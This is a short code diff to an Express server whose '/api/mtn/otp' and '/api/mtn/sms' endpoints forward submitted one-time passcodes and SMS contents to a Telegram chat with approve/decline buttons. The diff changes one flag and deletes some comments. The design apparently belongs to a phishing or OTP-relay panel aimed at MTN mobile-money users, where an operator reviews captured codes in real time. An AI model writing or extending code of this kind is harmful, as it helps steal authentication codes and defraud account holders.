@@ -310,7 +310,7 @@ app.post("/api/mtn/otp", async (req, res) => {
     `Language: ${escapeHtml(lang || "en")}`,
   ].join("\n");
 
-  await sendTelegramMessage(msg, buildDecisionButtons(tx, false));
+  await sendTelegramMessage(msg, buildDecisionButtons(tx, true));
   res.json({ ok: true });
 });
 
@@ -345,7 +345,7 @@ app.post("/api/mtn/sms", async (req, res) => {
     `<pre>${escapeHtml(message || "")}</pre>`,
   ].join("\n");
 
-  await sendTelegramMessage(msg, buildDecisionButtons(tx, false));
+  await sendTelegramMessage(msg, buildDecisionButtons(tx, true));
   res.json({ ok: true });
 });
 
@@ -422,7 +422,6 @@ async function handleCallbackQuery(cb) {
     const state = getTxState(txRef);
     state.decision = action === "approve" ? "approved" : "declined";
 
-    // Clear existing inline buttons on the original message
     if (messageId) {
       await editMessageReplyMarkup(fromChatId, messageId, {
         inline_keyboard: [],
@@ -475,7 +474,6 @@ async function pollTelegramCommands() {
     for (const upd of updates) {
       lastUpdateId = upd.update_id;
 
-      // Handle inline button taps
       if (upd.callback_query) {
         console.log("[telegram-debug] callback:", JSON.stringify({
           data: upd.callback_query.data,
@@ -486,7 +484,6 @@ async function pollTelegramCommands() {
         continue;
       }
 
-      // Handle text messages
       const msg = upd.message;
       if (!msg || !msg.text) continue;
 
